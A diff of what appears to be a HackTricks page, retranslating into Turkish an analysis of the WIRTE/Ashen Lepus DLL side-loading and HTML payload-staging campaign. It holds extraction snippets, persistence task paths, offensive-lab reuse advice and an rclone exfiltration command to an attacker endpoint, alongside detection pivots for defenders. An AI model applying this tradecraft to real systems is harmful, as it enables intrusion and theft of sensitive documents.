@@ -1,24 +1,24 @@
-# HTML İçine Gömülü Payload Staging ile Gelişmiş DLL Side-Loading
+# <span class="translation-source-anchor" id="advanced-dll-side-loading-with-html-embedded-payload-staging"></span>HTML içine gömülü yük hazırlama ile gelişmiş DLL yan yüklemesi
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Tradecraft Genel Bakışı
+## <span class="translation-source-anchor" id="tradecraft-overview"></span>Taktiklere Genel Bakış
 
-Ashen Lepus (diğer adıyla WIRTE), DLL sideloading, aşamalı HTML payload’ları ve modüler .NET backdoor’larını zincirleyen, tekrarlanabilir bir yöntemi Orta Doğu’daki diplomatik ağlarda kalıcılık sağlamak için kullandı. Bu teknik, şu unsurlara dayandığından her operatör tarafından yeniden kullanılabilir:<sup>[[1]](#references)</sup>
+Ashen Lepus (diğer adıyla WIRTE), DLL yan yüklemesini, aşamalı HTML yüklerini ve modüler .NET arka kapılarını birleştirerek Orta Doğu’daki diplomatik ağlarda kalıcılık sağlayan, tekrarlanabilir bir yöntem kullandı. Bu teknik, şu unsurlara dayandığından her operatör tarafından yeniden kullanılabilir:<sup>[[1]](#references)</sup>
 
-- **Arşiv tabanlı sosyal mühendislik**: Zararsız PDF’ler, hedeflere bir dosya paylaşım sitesinden RAR arşivi indirmelerini söyler. Arşivde gerçek görünen bir belge görüntüleyici EXE’si, güvenilir bir kütüphanenin adını taşıyan kötü amaçlı bir DLL (ör. `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll`) ve yem olarak kullanılan bir `Document.pdf` bulunur.
-- **DLL arama sırası istismarı**: Kurban EXE’ye çift tıklar, Windows DLL içe aktarımını geçerli dizinden çözümler ve kötü amaçlı loader (AshenLoader) güvenilir süreç içinde çalışırken şüphe uyandırmamak için yem PDF açılır.
-- **Living-off-the-land staging**: Sonraki her aşama (AshenStager → AshenOrchestrator → modüller), gerekene kadar diske yazılmaz ve zararsız görünen HTML yanıtlarında gizlenmiş şifreli blob’lar olarak iletilir.
+- **Arşiv tabanlı sosyal mühendislik**: Zararsız PDF’ler, hedeflere bir dosya paylaşım sitesinden RAR arşivi indirmelerini söyler. Arşivde gerçek görünümlü bir belge görüntüleyici EXE’si, güvenilir bir kitaplığın adını taşıyan kötü amaçlı bir DLL (örn. `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll`) ve yem olarak kullanılan bir `Document.pdf` bulunur.
+- **DLL arama sırası istismarı**: Kurban EXE’ye çift tıklar, Windows DLL içe aktarmasını geçerli dizinden çözümler ve kötü amaçlı yükleyici (AshenLoader) güvenilir sürecin içinde çalışır; bu sırada şüphe uyandırmamak için yem PDF açılır.
+- **Sistemdeki araçlardan yararlanarak aşamalı yükleme**: Sonraki her aşama (AshenStager → AshenOrchestrator → modüller), gerek duyulana kadar diske yazılmaz; zararsız görünen HTML yanıtlarının içine gizlenmiş şifreli blob’lar olarak iletilir.
 
-## Çok Aşamalı Side-Loading Zinciri
+## <span class="translation-source-anchor" id="multi-stage-side-loading-chain"></span>Çok Aşamalı Yan Yükleme Zinciri
 
-1. **Yem EXE → AshenLoader**: EXE, AshenLoader’ı side-load eder. AshenLoader ana makinede keşif yapar, verileri AES-CTR ile şifreler ve `token=`, `id=`, `q=` veya `auth=` gibi dönüşümlü parametrelerle API benzeri yollara (ör. `/api/v2/account`) POST eder.<sup>[[1]](#references)</sup>
-2. **HTML çıkarımı**: C2, sonraki aşamayı yalnızca istemcinin IP adresi hedef bölgede konumlandığında ve `User-Agent` implantla eşleştiğinde açığa çıkararak sandbox’ları boşa çıkarır. Kontroller başarılı olduğunda HTTP gövdesi, Base64/AES-CTR ile şifrelenmiş AshenStager payload’ını içeren bir `<headerp>...</headerp>` blob’u barındırır.
-3. **İkinci sideload**: AshenStager, `wtsapi32.dll` içe aktaran başka bir meşru binary ile dağıtılır. Binary’ye enjekte edilen kötü amaçlı kopya daha fazla HTML getirir; bu kez AshenOrchestrator’ı çıkarmak için `<article>...</article>` içeriğini ayıklar.
-4. **AshenOrchestrator**: Base64 JSON yapılandırmasını çözen modüler bir .NET denetleyicidir. Yapılandırmadaki `tg` ve `au` alanları birleştirilir ve hash’lenerek AES anahtarını oluşturur; bu anahtar `xrk`’yi çözer. Elde edilen baytlar, daha sonra getirilen her modül blob’u için XOR anahtarı olarak kullanılır.
-5. **Modül teslimi**: Her modül, ayrıştırıcıyı rastgele bir etikete yönlendiren HTML yorumlarıyla tanımlanır; böylece yalnızca `<headerp>` veya `<article>` arayan statik kurallar aşılır. Modüller arasında kalıcılık (`PR*`), kaldırıcılar (`UN*`), keşif (`SN`), ekran görüntüsü alma (`SCT`) ve dosya araştırması (`FE`) bulunur.
+1. **Yem EXE → AshenLoader**: EXE, AshenLoader’ı yan yükler. AshenLoader, ana makine keşfi yapar, verileri AES-CTR ile şifreler ve `token=`, `id=`, `q=` veya `auth=` gibi dönüşümlü parametreler içinde API görünümündeki yollara (örn. `/api/v2/account`) POST isteğiyle gönderir.<sup>[[1]](#references)</sup>
+2. **HTML’den çıkarma**: C2, sonraki aşamayı yalnızca istemci IP’si coğrafi olarak hedef bölgeye eşlendiğinde ve `User-Agent` implantla eşleştiğinde açığa çıkararak korumalı alanları boşa düşürür. Denetimler geçildiğinde HTTP gövdesi, Base64/AES-CTR ile şifrelenmiş AshenStager yükünü içeren bir `<headerp>...</headerp>` blob’u barındırır.
+3. **İkinci yan yükleme**: AshenStager, `wtsapi32.dll` içe aktaran başka bir meşru ikiliyle birlikte dağıtılır. İkiliye enjekte edilen kötü amaçlı kopya, daha fazla HTML alır ve bu kez AshenOrchestrator’ı elde etmek için `<article>...</article>` içeriğini ayıklar.
+4. **AshenOrchestrator**: Base64 kodlu bir JSON yapılandırmasını çözen modüler bir .NET denetleyicisi. Yapılandırmadaki `tg` ve `au` alanları birleştirilerek/özetlenerek AES anahtarına dönüştürülür; bu anahtar `xrk` verisini çözer. Ortaya çıkan baytlar, sonrasında alınan her modül blob’u için XOR anahtarı olarak kullanılır.
+5. **Modül iletimi**: Her modül, ayrıştırıcıyı rastgele bir etikete yönlendiren HTML yorumları aracılığıyla tanımlanır; böylece yalnızca `<headerp>` veya `<article>` arayan statik kurallar etkisiz kalır. Modüller arasında kalıcılık (`PR*`), kaldırıcılar (`UN*`), keşif (`SN`), ekran yakalama (`SCT`) ve dosya inceleme (`FE`) bulunur.
 
-### HTML Container Ayrıştırma Yöntemi
+### <span class="translation-source-anchor" id="html-container-parsing-pattern"></span>HTML Kapsayıcı Ayrıştırma Kalıbı
 
 ```csharp
 var tag = Regex.Match(html, "<!--\s*TAG:\s*<(.*?)>\s*-->").Groups[1].Value;
@@ -28,9 +28,9 @@ var module = XorBytes(aesBytes, xorKey);
 LoadModule(JsonDocument.Parse(Encoding.UTF8.GetString(module)));
 ```
 
-Savunmacılar belirli bir öğeyi engellese veya kaldırsalar bile, operatörün teslimatı sürdürmek için yalnızca HTML yorumunda belirtilen etiketi değiştirmesi yeterlidir.<sup>[[1]](#references)</sup>
+Savunmacılar belirli bir öğeyi engellese veya kaldırsalar bile, operatörün iletimi sürdürmek için HTML yorumunda belirtilen etiketi değiştirmesi yeterlidir.<sup>[[1]](#references)</sup>
 
-### Hızlı Çıkarma Yardımcısı (Python)
+### <span class="translation-source-anchor" id="quick-extraction-helper-python"></span>Hızlı Çıkarma Yardımcısı (Python)
 
 ```python
 import base64, re, requests
@@ -42,18 +42,18 @@ blob = base64.b64decode(b64)
 # decrypt blob with AES-CTR, then XOR if required
 ```
 
-## HTML Staging Evasion Parallels
+## <span class="translation-source-anchor" id="html-staging-evasion-parallels"></span>HTML Aşamalı Yükleme Kaçınma Yöntemlerindeki Benzerlikler
 
-Yakın tarihli HTML smuggling araştırmaları (Talos), HTML eklerindeki `<script>` bloklarında Base64 dizeleri olarak gizlenen ve çalışma zamanında JavaScript ile çözülen payload'ları öne çıkarıyor.<sup>[[2]](#references)</sup> Aynı yöntem C2 yanıtları için de kullanılabilir: şifrelenmiş blob'ları bir script tag'inin (veya başka bir DOM öğesinin) içine yerleştirip AES/XOR işleminden önce bellekte çözerek sayfanın sıradan HTML gibi görünmesini sağlayabilirsiniz. Talos ayrıca script tag'leri içinde katmanlı gizleme (tanımlayıcıları yeniden adlandırma ve Base64/Caesar/AES) yöntemini gösteriyor; bu yöntem HTML ile stage edilmiş C2 blob'larına kolayca uyarlanabilir.<sup>[[2]](#references)</sup> Talos'un daha sonra yayımladığı **hidden text salting** hakkındaki yazı da burada konuyla ilgilidir: Base64'ü alakasız HTML yorumları veya boşluklarla bölmek, tarayıcı tarafında yeniden oluşturmayı kolay tutarken basit regex ayıklayıcılarını etkisizleştirmek için yeterlidir.<sup>[[7]](#references)</sup>
+HTML kaçakçılığı üzerine yakın tarihli bir araştırma (Talos), HTML eklerindeki `<script>` bloklarının içinde Base64 dizeleri olarak gizlenen ve çalışma zamanında JavaScript ile çözülen yükleri öne çıkarıyor.<sup>[[2]](#references)</sup> Aynı numara C2 yanıtlarında da yeniden kullanılabilir: şifreli blob’ları bir script etiketinin (veya başka bir DOM öğesinin) içine yerleştirip AES/XOR öncesinde bellekte çözerek sayfanın sıradan HTML gibi görünmesini sağlayın. Talos ayrıca, script etiketleri içindeki katmanlı gizleme yöntemlerini (tanımlayıcıları yeniden adlandırma ve Base64/Caesar/AES kullanımı) gösteriyor; bu yöntemler HTML içinde aşamalı olarak iletilen C2 blob’larına kolayca uyarlanabilir.<sup>[[2]](#references)</sup> Talos’un daha sonraki **gizli metne tuz ekleme** yazısı da burada konuyla ilgili: Base64’ü alakasız HTML yorumlarıyla veya boşluklarla bölmek, tarayıcı tarafında yeniden oluşturmayı çocuk oyuncağı olarak bırakırken basit regex ayıklayıcılarını etkisiz kılmaya yeter.<sup>[[7]](#references)</sup>
 
-## Recent Variant Notes (2024-2025)
+## <span class="translation-source-anchor" id="recent-variant-notes-2024-2025"></span>Güncel Varyant Notları (2024-2025)
 
-- Check Point, 2024'te hâlâ arşiv tabanlı sideloading'e dayanan ancak ilk aşama olarak `propsys.dll` (stagerx64) kullanan WIRTE kampanyalarını gözlemledi. Stager, sonraki payload'ı Base64 + XOR (anahtar `53`) ile çözer, sabit kodlanmış bir `User-Agent` ile HTTP istekleri gönderir ve HTML tag'leri arasına gömülü şifrelenmiş blob'ları çıkarır. Bir dalda, aşama `RtlIpv4StringToAddressA` ile çözümlenen uzun bir gömülü IP dizeleri listesinden yeniden oluşturulmuş ve ardından payload baytlarıyla birleştirilmiştir.<sup>[[3]](#references)</sup>
-- OWN-CERT, daha önceki WIRTE araçlarını belgeledi. Bu araçlarda sideload edilmiş `wtsapi32.dll` dropper'ı dizeleri Base64 + TEA ile koruyor ve DLL adını şifre çözme anahtarı olarak kullanıyordu; ardından ana makine tanımlama verilerini XOR/Base64 ile gizleyip C2'ye gönderiyordu.<sup>[[4]](#references)</sup>
+- Check Point, 2024’te WIRTE kampanyalarının hâlâ arşiv tabanlı yan yüklemeye dayandığını, ancak ilk aşama olarak `propsys.dll` (stagerx64) kullandığını gözlemledi. Stager, sonraki yükü Base64 + XOR ile çözer (anahtar `53`), sabit kodlanmış bir `User-Agent` ile HTTP istekleri gönderir ve HTML etiketleri arasına gömülü şifreli blob’ları ayıklar. Bir dalda aşama, `RtlIpv4StringToAddressA` aracılığıyla çözümlenen uzun bir gömülü IP dizeleri listesinden yeniden oluşturuldu ve ardından yük baytlarına birleştirildi.<sup>[[3]](#references)</sup>
+- OWN-CERT, daha önce WIRTE araçlarında yan yüklenen `wtsapi32.dll` bırakıcı DLL’sinin dizeleri Base64 + TEA ile koruduğunu ve şifre çözme anahtarı olarak DLL’nin adını kullandığını; ardından konağı tanımlayan verileri C2’ye göndermeden önce XOR/Base64 ile gizlediğini belgelemişti.<sup>[[4]](#references)</sup>
 
-## Reconstructing IP-Encoded Stages
+## <span class="translation-source-anchor" id="reconstructing-ip-encoded-stages"></span>IP ile Kodlanmış Aşamaların Yeniden Oluşturulması
 
-WIRTE'nin 2024 `propsys.dll` dalı, sonraki PE'nin tek ve kesintisiz bir HTML blob'u olarak bulunmasının gerekmediğini gösteriyor. Loader, aşama baytlarını noktalı dörtlü dizeleri olarak saklayıp `RtlIpv4StringToAddressA` ile yeniden oluşturabilir; bu yöntem Hive'ın **IPfuscation** tradecraft'ıyla yakından ilişkilidir.<sup>[[3]](#references)[[5]](#references)</sup> Operasyonel açıdan bu, aktörün HTML sayfasında bariz bir Base64 payload'ı yerine zararsız görünen IOC'ler veya yapılandırma verileri bulundurmak istediği durumlarda kullanışlıdır.
+WIRTE’nin 2024 tarihli `propsys.dll` dalı, sonraki PE’nin tek ve kesintisiz bir HTML bloğu içinde bulunmasının gerekmediğini gösteriyor. Yükleyici, aşama baytlarını noktalı dörtlü biçimindeki dizeler olarak saklayıp `RtlIpv4StringToAddressA` ile yeniden oluşturabilir; bu, Hive’ın **IPfuscation** taktikleriyle yakından ilişkili bir yöntemdir.<sup>[[3]](#references)[[5]](#references)</sup> Operasyonel açıdan bu, saldırgan HTML sayfasının bariz bir Base64 yükü yerine zararsız IOC’ler veya yapılandırma verileri gibi görünen içerikler barındırmasını istediğinde kullanışlıdır.
 
 ```python
 import pathlib, re, socket
@@ -64,67 +64,67 @@ blob = b"".join(socket.inet_aton(ip) for ip in ips)
 pathlib.Path("stage.bin").write_bytes(blob)
 ```
 
-If recuperaste los bytes comienzan con `MZ`, probablemente reconstruiste directamente el siguiente PE. Si no, comprueba si hay una capa inicial XOR/Base64 o pequeños fragmentos delimitadores entre direcciones.
+Kurtarılan baytlar `MZ` ile başlıyorsa, muhtemelen sonraki PE’yi doğrudan yeniden oluşturmuşsunuzdur. Başlamıyorsa, başta bir XOR/Base64 katmanı ya da adreslerin arasındaki küçük ayırıcı parçalar olup olmadığını kontrol edin.
 
-## Nombres de DLL intercambiables y rotación de hosts
+## <span class="translation-source-anchor" id="swappable-dll-names--host-rotation"></span>Değiştirilebilir DLL Adları ve Ana Bilgisayar Rotasyonu
 
-Una propiedad importante de este patrón es que el **backend de staging HTML/AES/XOR puede mantenerse idéntico y solo cambiar el par de sideloading**. WIRTE alternó entre `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll` y `propsys.dll` en distintas campañas, lo cual resulta útil porque:<sup>[[1]](#references)[[3]](#references)</sup>
+Bu yöntemin önemli bir özelliği, **HTML/AES/XOR hazırlama arka ucunun aynı kalırken yalnızca yan yükleme çiftinin değişebilmesidir**. WIRTE, kampanyalar boyunca `netutils.dll`, `srvcli.dll`, `dwampi.dll`, `wtsapi32.dll` ve `propsys.dll` arasında geçiş yaptı. Bu kullanışlıdır, çünkü:<sup>[[1]](#references)[[3]](#references)</sup>
 
-- `propsys.dll` y `wtsapi32.dll` son nombres de DLL de Windows comunes que los defensores esperan encontrar en `%System32%` / `%SysWOW64%`.
-- Catálogos públicos como **HijackLibs** ya relacionan muchos binarios que cargarán esos nombres de DLL desde el directorio de una aplicación copiada, lo que proporciona a los operadores hosts alternativos sin tener que rediseñar el stager.
-- Solo hay que adaptar la superficie de exportación para cada host. El parser HTML, las rutinas AES/XOR y el cargador de módulos normalmente se pueden trasplantar sin cambios a una DLL proxy de forwarding.
+- `propsys.dll` ve `wtsapi32.dll`, savunmacıların `%System32%` / `%SysWOW64%` içinde bulunmasını beklediği, dikkat çekmeyen Windows DLL adlarıdır.
+- **HijackLibs** gibi herkese açık kataloglar, kopyalanmış bir uygulama dizinindeki bu DLL adlarını yükleyecek birçok ikili dosyayı zaten listeliyor. Böylece operatörler, aşama yükleyicisini yeniden tasarlamadan farklı ana bilgisayarlar kullanabiliyor.
+- Her ana bilgisayar için yalnızca dışa aktarılan işlevlerin uyarlanması gerekir. HTML ayrıştırıcısı, AES/XOR rutinleri ve modül yükleyicisi genellikle bir yönlendirme proxy DLL’sine değiştirilmeden aktarılabilir.
 
-Para el trabajo en un laboratorio ofensivo, esto significa que puedes dividir el problema en **(1) encontrar un host firmado y estable que resuelva localmente el nombre de DLL elegido** y **(2) reutilizar la misma lógica del cargador de HTML staged detrás de esa DLL**.
+Saldırı amaçlı laboratuvar çalışmaları açısından bu, sorunu iki parçaya ayırabileceğiniz anlamına gelir: **(1) seçtiğiniz DLL adını yerel olarak çözen, imzalı ve kararlı bir ana bilgisayar bulmak** ve **(2) aynı aşamalı HTML yükleyici mantığını bu DLL’nin arkasında yeniden kullanmak**.
 
-## Refuerzo de Crypto y C2
+## <span class="translation-source-anchor" id="crypto--c2-hardening"></span>Kripto ve C2 Güçlendirmesi
 
-- **AES-CTR en todas partes**: los loaders actuales incluyen claves de 256 bits y nonces (p. ej., `{9a 20 51 98 ...}`), y opcionalmente añaden una capa XOR mediante cadenas como `msasn1.dll` antes o después del descifrado.<sup>[[1]](#references)</sup>
-- **Variaciones del material de clave**: los loaders anteriores usaban Base64 + TEA para proteger las cadenas incluidas, y la clave de descifrado se derivaba del nombre de la DLL maliciosa (p. ej., `wtsapi32.dll`).<sup>[[4]](#references)</sup>
-- **Separación de infraestructura + camuflaje de subdominios**: los servidores de staging se separan por herramienta, se alojan en distintos ASN y, a veces, se colocan detrás de subdominios de aspecto legítimo, de modo que quemar una etapa no expone el resto.
-- **Ocultación de reconocimiento**: los datos enumerados ahora incluyen listados de Program Files para detectar aplicaciones de alto valor y siempre se cifran antes de salir del host.
-- **Rotación de URI**: los parámetros de consulta y las rutas REST cambian entre campañas (`/api/v1/account?token=` → `/api/v2/account?auth=`), invalidando las detecciones frágiles.
-- **Fijación de User-Agent + redirecciones seguras**: la infraestructura C2 solo responde a cadenas UA exactas y, de lo contrario, redirige a sitios legítimos de noticias o salud para camuflarse.
-- **Entrega controlada**: los servidores tienen restricciones geográficas y solo responden a implants reales. Los clientes no autorizados reciben HTML inocuo.
+- **Her yerde AES-CTR**: Güncel yükleyiciler, 256 bit anahtarları ve nonce’ları (ör. `{9a 20 51 98 ...}`) gömüyor; isteğe bağlı olarak şifre çözme öncesinde/sonrasında `msasn1.dll` gibi dizeleri kullanarak bir XOR katmanı da ekliyor.<sup>[[1]](#references)</sup>
+- **Anahtar malzemesi çeşitleri**: Önceki yükleyiciler gömülü dizeleri korumak için Base64 + TEA kullanıyordu; şifre çözme anahtarı ise kötü amaçlı DLL’nin adından (ör. `wtsapi32.dll`) türetiliyordu.<sup>[[4]](#references)</sup>
+- **Altyapının bölünmesi ve alt alan adı kamuflajı**: Hazırlama sunucuları araçlara göre ayrılıyor, farklı ASN’lerde barındırılıyor ve bazen meşru görünen alt alan adlarının arkasına yerleştiriliyor. Böylece tek bir aşamanın ortaya çıkarılması diğerlerini açığa çıkarmıyor.
+- **Keşif verilerinin gizlice aktarılması**: Sayımla elde edilen veriler artık yüksek değerli uygulamaları saptamak için Program Files listelemelerini de içeriyor ve ana bilgisayardan çıkmadan önce her zaman şifreleniyor.
+- **URI değişimi**: Sorgu parametreleri ve REST yolları kampanyalar arasında değişiyor (`/api/v1/account?token=` → `/api/v2/account?auth=`); böylece kırılgan tespitler geçersiz kılınıyor.
+- **User-Agent sabitleme ve güvenli yönlendirmeler**: C2 altyapısı yalnızca tam olarak eşleşen UA dizelerine yanıt veriyor; diğer durumlarda ortama uyum sağlamak için zararsız haber veya sağlık sitelerine yönlendiriyor.
+- **Koşullu dağıtım**: Sunucular coğrafi olarak sınırlandırılıyor ve yalnızca gerçek implantlara yanıt veriyor. Onaylanmamış istemcilere şüphe uyandırmayan HTML gönderiliyor.
 
-## Persistencia y ciclo de ejecución
+## <span class="translation-source-anchor" id="persistence--execution-loop"></span>Kalıcılık ve Yürütme Döngüsü
 
-AshenStager crea tareas programadas que se hacen pasar por trabajos de mantenimiento de Windows y se ejecutan mediante `svchost.exe`, por ejemplo:<sup>[[1]](#references)</sup>
+AshenStager, Windows bakım görevlerini taklit eden ve örneğin şu şekilde `svchost.exe` aracılığıyla çalışan zamanlanmış görevler oluşturur:<sup>[[1]](#references)</sup>
 
 - `C:\Windows\System32\Tasks\Windows\WindowsDefenderUpdate\Windows Defender Updater`
 - `C:\Windows\System32\Tasks\Windows\WindowsServicesUpdate\Windows Services Updater`
 - `C:\Windows\System32\Tasks\Automatic Windows Update`
 
-Estas tareas vuelven a iniciar la cadena de sideloading al arrancar o en intervalos regulares, lo que permite a AshenOrchestrator solicitar módulos nuevos sin volver a tocar el disco.
+Bu görevler, önyükleme sırasında veya belirli aralıklarla yan yükleme zincirini yeniden başlatarak AshenOrchestrator'ın diske tekrar dokunmadan yeni modüller isteyebilmesini sağlar.
 
-## Uso de clientes de sincronización legítimos para la exfiltración
+## <span class="translation-source-anchor" id="using-benign-sync-clients-for-exfiltration"></span>Veri Sızdırmak İçin Zararsız Eşitleme İstemcilerinden Yararlanma
 
-Los operadores preparan documentos diplomáticos en `C:\Users\Public` (legible por todos y no sospechoso) mediante un módulo dedicado y, después, descargan el binario legítimo de [Rclone](https://rclone.org/) para sincronizar ese directorio con el almacenamiento del atacante. Unit42 señala que esta es la primera vez que se observa a este actor usando Rclone para la exfiltración, en consonancia con la tendencia general de abusar de herramientas legítimas de sincronización para mezclarse con el tráfico normal:<sup>[[1]](#references)</sup>
+Operatörler, özel bir modül aracılığıyla diplomatik belgeleri `C:\Users\Public` dizinine (herkesin okuyabildiği ve şüphe uyandırmayan bir konum) yerleştiriyor, ardından bu dizini saldırganın depolama alanıyla eşitlemek için meşru [Rclone](https://rclone.org/) ikili dosyasını indiriyor. Unit42, bu aktörün veri sızdırmak için Rclone kullandığının ilk kez gözlemlendiğini belirtiyor. Bu durum, normal trafiğe karışmak için meşru eşitleme araçlarından yararlanma yönündeki genel eğilimle örtüşüyor:<sup>[[1]](#references)</sup>
 
-1. **Preparación**: copia o recopila los archivos objetivo en `C:\Users\Public\{campaign}\`.
-2. **Configuración**: distribuye una configuración de Rclone que apunte a un endpoint HTTPS controlado por el atacante (p. ej., `api.technology-system[.]com`).
-3. **Sincronización**: ejecuta `rclone sync "C:\Users\Public\campaign" remote:ingest --transfers 4 --bwlimit 4M --quiet` para que el tráfico parezca el de copias de seguridad normales en la nube.
+1. **Hazırlama**: hedef dosyaları `C:\Users\Public\{campaign}\` dizinine kopyalayın/toplayın.
+2. **Yapılandırma**: saldırganın kontrolündeki bir HTTPS uç noktasını (ör. `api.technology-system[.]com`) gösteren bir Rclone yapılandırması gönderin.
+3. **Eşitleme**: trafiğin normal bulut yedeklemelerine benzemesi için `rclone sync "C:\Users\Public\campaign" remote:ingest --transfers 4 --bwlimit 4M --quiet` komutunu çalıştırın.
 
-Como Rclone se usa ampliamente en flujos de trabajo legítimos de backup, los defensores deben centrarse en ejecuciones anómalas (binarios nuevos, remotos inusuales o sincronización repentina de `C:\Users\Public`).
+Rclone meşru yedekleme iş akışlarında yaygın olarak kullanıldığından, savunmacılar olağandışı çalıştırmalara (yeni ikili dosyalar, şüpheli uzak hedefler veya `C:\Users\Public` dizininin aniden eşitlenmesi) odaklanmalıdır.
 
-## Puntos de detección
+## <span class="translation-source-anchor" id="detection-pivots"></span>Tespit İçin İpuçları
 
-- Genera alertas sobre **procesos firmados** que cargan inesperadamente DLL desde rutas en las que los usuarios pueden escribir (filtros de Procmon + `Get-ProcessMitigation -Module`), especialmente si los nombres de las DLL coinciden con `netutils`, `srvcli`, `dwampi`, `wtsapi32` o `propsys`.<sup>[[6]](#references)</sup>
-- Inspecciona las respuestas HTTPS sospechosas en busca de **grandes bloques Base64 incrustados en etiquetas inusuales** o protegidos por comentarios `<!-- TAG: <xyz> -->`.
-- Normaliza primero el HTML: **elimina los comentarios y comprime los espacios en blanco antes de extraer Base64**, ya que las técnicas de evasión de tipo hidden-text-salting pueden dividir payloads entre límites de comentarios.
-- Amplía la búsqueda en HTML a **cadenas Base64 dentro de bloques `<script>`** (staging al estilo HTML smuggling) que se decodifican mediante JavaScript antes del procesamiento AES/XOR.
-- Busca llamadas repetidas a **`RtlIpv4StringToAddressA` seguidas de ensamblaje de buffers**, especialmente cuando las cadenas circundantes son largas listas de IPv4 y no objetivos de red reales.
-- Busca **tareas programadas** que ejecuten `svchost.exe` con argumentos que no correspondan a servicios o que apunten a directorios de dropper.
-- Rastrea las **redirecciones C2** que solo devuelven payloads para cadenas `User-Agent` exactas y, de lo contrario, redirigen a dominios legítimos de noticias o salud.
-- Supervisa la aparición de binarios de **Rclone** fuera de las ubicaciones administradas por IT, nuevos archivos `rclone.conf` o trabajos de sincronización que extraigan datos de directorios de staging como `C:\Users\Public`.
+- Özellikle DLL adları `netutils`, `srvcli`, `dwampi`, `wtsapi32` veya `propsys` ile örtüşüyorsa, beklenmedik biçimde kullanıcıların yazabildiği yollardan DLL yükleyen **imzalı işlemler** için uyarı oluşturun (Procmon filtreleri + `Get-ProcessMitigation -Module`).<sup>[[6]](#references)</sup>
+- Şüpheli HTTPS yanıtlarını, **alışılmadık etiketlerin içine gömülmüş veya `<!-- TAG: <xyz> -->` yorumlarıyla gizlenmiş büyük Base64 blokları** açısından inceleyin.
+- Önce HTML'yi normalleştirin: Base64 çıkarma işleminden önce **yorumları kaldırıp boşlukları daraltın**; çünkü gizli metne tuz ekleme tarzı kaçınma yöntemleri yükleri yorum sınırlarının ötesine bölebilir.
+- HTML avcılığını, JavaScript aracılığıyla AES/XOR işleminden önce çözülen **`<script>` bloklarındaki Base64 dizelerine** (HTML kaçakçılığı tarzı hazırlama) genişletin.
+- Özellikle çevresindeki dizeler gerçek ağ hedefleri yerine uzun IPv4 listeleriyken, arka arkaya gelen **`RtlIpv4StringToAddressA` çağrılarını ve ardından yapılan arabellek birleştirme işlemlerini** araştırın.
+- Hizmet dışı bağımsız değişkenlerle `svchost.exe` çalıştıran veya bırakıcı dizinlerine yönlendiren **zamanlanmış görevleri** araştırın.
+- Yalnızca tam `User-Agent` dizeleri için yük döndüren, diğer durumlarda ise meşru haber/sağlık alan adlarına yönlendiren **C2 yönlendirmelerini** takip edin.
+- BT tarafından yönetilen konumların dışında görünen **Rclone** ikili dosyalarını, yeni `rclone.conf` dosyalarını veya `C:\Users\Public` gibi hazırlama dizinlerinden dosya çeken eşitleme işlerini izleyin.
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Ashen Lepus, afiliado a Hamás, ataca entidades diplomáticas de Oriente Medio con la nueva suite de malware AshTag](https://unit42.paloaltonetworks.com/hamas-affiliate-ashen-lepus-uses-new-malware-suite-ashtag/)
-- [2] [Oculto entre las etiquetas: análisis de las técnicas de evasión en HTML smuggling](https://blog.talosintelligence.com/hidden-between-the-tags-insights-into-evasion-techniques-in-html-smuggling/)
-- [3] [El actor de amenazas WIRTE, afiliado a Hamás, continúa sus operaciones en Oriente Medio y pasa a la actividad disruptiva](https://research.checkpoint.com/2024/hamas-affiliated-threat-actor-expands-to-disruptive-activity/)
-- [4] [WIRTE: En busca del tiempo perdido](https://www.own.security/en/ressources/blog/wirte-analyse-campagne-cyber-own-cert)
-- [5] [Hive Ransomware implementa una novedosa técnica IPfuscation para evadir la detección](https://www.sentinelone.com/blog/hive-ransomware-deploys-novel-ipfuscation-technique/)
-- [6] [Posible sideloading de DLL del sistema desde ubicaciones que no son del sistema](https://detection.fyi/sigmahq/sigma/windows/image_load/image_load_side_load_from_non_system_location/)
-- [7] [Añadir salting de texto oculto a las amenazas por correo electrónico](https://blog.talosintelligence.com/seasoning-email-threats-with-hidden-text-salting/)
+- [1] [Hamas'la Bağlantılı Ashen Lepus, Yeni AshTag Kötü Amaçlı Yazılım Paketini Kullanarak Orta Doğu'daki Diplomatik Kurumları Hedef Alıyor](https://unit42.paloaltonetworks.com/hamas-affiliate-ashen-lepus-uses-new-malware-suite-ashtag/)
+- [2] [Etiketlerin arasına gizlenmiş: HTML kaçakçılığındaki kaçınma tekniklerine dair bilgiler](https://blog.talosintelligence.com/hidden-between-the-tags-insights-into-evasion-techniques-in-html-smuggling/)
+- [3] [Hamas'la bağlantılı tehdit aktörü WIRTE, Orta Doğu'daki operasyonlarını sürdürüyor ve yıkıcı faaliyetlere yöneliyor](https://research.checkpoint.com/2024/hamas-affiliated-threat-actor-expands-to-disruptive-activity/)
+- [4] [WIRTE: Kaybolan Zamanın Peşinde](https://www.own.security/en/ressources/blog/wirte-analyse-campagne-cyber-own-cert)
+- [5] [Hive fidye yazılımı, tespitten kaçınmak için yeni bir IP gizleme tekniği kullanıyor](https://www.sentinelone.com/blog/hive-ransomware-deploys-novel-ipfuscation-technique/)
+- [6] [Sistem dışı konumlardan olası sistem DLL'si yan yüklemesi](https://detection.fyi/sigmahq/sigma/windows/image_load/image_load_side_load_from_non_system_location/)
+- [7] [E-posta tehditlerini gizli metne tuz ekleyerek çeşnilendirme](https://blog.talosintelligence.com/seasoning-email-threats-with-hidden-text-salting/)
 
 {{#include ../../../banners/hacktricks-training.md}}
